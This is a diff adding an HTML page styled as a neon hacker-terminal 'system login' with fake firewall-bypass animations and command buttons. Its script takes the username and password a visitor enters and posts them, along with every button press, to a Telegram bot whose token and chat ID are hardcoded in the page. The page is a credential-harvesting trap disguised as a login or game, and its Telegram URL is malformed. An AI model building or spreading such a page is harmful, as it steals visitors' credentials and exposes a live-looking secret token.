@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NEXUS PROTOCOL v4.0</title>
+    <style>
+        :root { --neon: #00ff41; --bg: #030303; --alert: #ff003c; }
+        body { background: var(--bg); color: var(--neon); font-family: 'Courier New', monospace; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        .box { border: 2px solid var(--neon); padding: 40px; box-shadow: 0 0 25px rgba(0, 255, 65, 0.2); background: #000; width: 380px; text-align: center; }
+        .hidden { display: none; }
+        input { background: transparent; border: 1px solid var(--neon); color: var(--neon); padding: 12px; margin: 10px 0; width: 100%; box-sizing: border-box; outline: none; }
+        button { background: var(--neon); color: black; border: none; padding: 15px; width: 100%; font-weight: bold; cursor: pointer; text-transform: uppercase; margin-top: 15px; transition: 0.3s; }
+        button:hover { background: #fff; box-shadow: 0 0 20px var(--neon); }
+        .progress-container { width: 100%; background: #111; height: 12px; margin-top: 20px; border: 1px solid var(--neon); }
+        .progress-bar { width: 0%; height: 100%; background: var(--neon); box-shadow: 0 0 10px var(--neon); }
+        .logs { font-size: 11px; text-align: left; height: 80px; overflow: hidden; color: #008822; margin-top: 10px; }
+        .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 20px; }
+    </style>
+</head>
+<body>
+
+    <!-- STAGE 1: SECURE LOGIN -->
+    <div id="p1" class="box">
+        <h2 style="letter-spacing: 5px;">SYSTEM LOGIN</h2>
+        <div class="logs" id="matrix"></div>
+        <input type="text" id="user" placeholder="OPERATOR_ID">
+        <input type="password" id="pass" placeholder="SECRET_ACCESS_KEY">
+        <button onclick="beginSequence()">INITIALIZE UPLINK</button>
+    </div>
+
+    <!-- STAGE 2: ACTION LOADING -->
+    <div id="p2" class="box hidden">
+        <h2 id="loadStatus">BYPASSING FIREWALL</h2>
+        <div class="progress-container"><div id="bar" class="progress-bar"></div></div>
+        <p id="perc">0%</p>
+        <div class="logs" id="console"></div>
+    </div>
+
+    <!-- STAGE 3: COMMAND CENTER -->
+    <div id="p3" class="box hidden">
+        <h2 style="color: var(--alert);">COMMAND ACTIVE</h2>
+        <p>REMOTE BOT SYNCED</p>
+        <div class="grid">
+            <button onclick="trigger('SATELLITE_SCAN')">SCAN</button>
+            <button onclick="trigger('NETWORK_OVERRIDE')">OVERRIDE</button>
+            <button onclick="trigger('EXTRACT_DATA')">EXTRACT</button>
+            <button onclick="trigger('ERASE_FOOTPRINT')">ERASE</button>
+        </div>
+        <button onclick="location.reload()" style="background:#222; color:#fff; font-size: 10px;">LOGOUT</button>
+    </div>
+
+    <script>
+        // YOUR HARDCODED DETAILS
+        const TOKEN = "8213999466:AAFFCc20hS4wFlOa7rAADbVtlkk2xcZT2ko";
+        const CHAT_ID = "6458764635";
+
+        // Matrix background filler
+        setInterval(() => {
+            const m = document.getElementById('matrix');
+            if(m) m.innerText += Math.random().toString(36).substring(2, 5) + " ";
+        }, 200);
+
+        async function postToTelegram(text) {
+            const url = `https://api.telegram.org{TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+                });
+            } catch(e) { console.error("Link failed"); }
+        }
+
+        function beginSequence() {
+            const u = document.getElementById('user').value;
+            const p = document.getElementById('pass').value;
+            if(!u || !p) return alert("ACCESS DENIED: Credentials Missing");
+
+            // Report Login immediately
+            postToTelegram(`🔓 [NEW LOGIN]\nOperator: ${u}\nKey: ${p}\nStatus: Entering System...`);
+
+            document.getElementById('p1').classList.add('hidden');
+            document.getElementById('p2').classList.remove('hidden');
+
+            let w = 0;
+            const b = document.getElementById('bar');
+            const c = document.getElementById('console');
+            const lS = document.getElementById('loadStatus');
+            const steps = ["Infiltrating Nodes...", "Decrypting RSA...", "Handshake Success.", "Nexus Connected."];
+
+            const int = setInterval(() => {
+                w++;
+                b.style.width = w + "%";
+                document.getElementById('perc').innerText = w + "%";
+                
+                if(w % 25 === 0) {
+                    c.innerText += "> " + steps[Math.floor(w/26)] + "\n";
+                    lS.innerText = steps[Math.floor(w/26)];
+                }
+
+                if(w >= 100) {
+                    clearInterval(int);
+                    document.getElementById('p2').classList.add('hidden');
+                    document.getElementById('p3').classList.remove('hidden');
+                }
+            }, 40); // Total loading time approx 4 seconds
+        }
+
+        function trigger(action) {
+            postToTelegram(`⚠️ [ALERT]: Action "${action}" triggered by Operator.`);
+            alert("COMMAND SENT TO TELEGRAM");
+        }
+    </script>
+</body>
+</html>
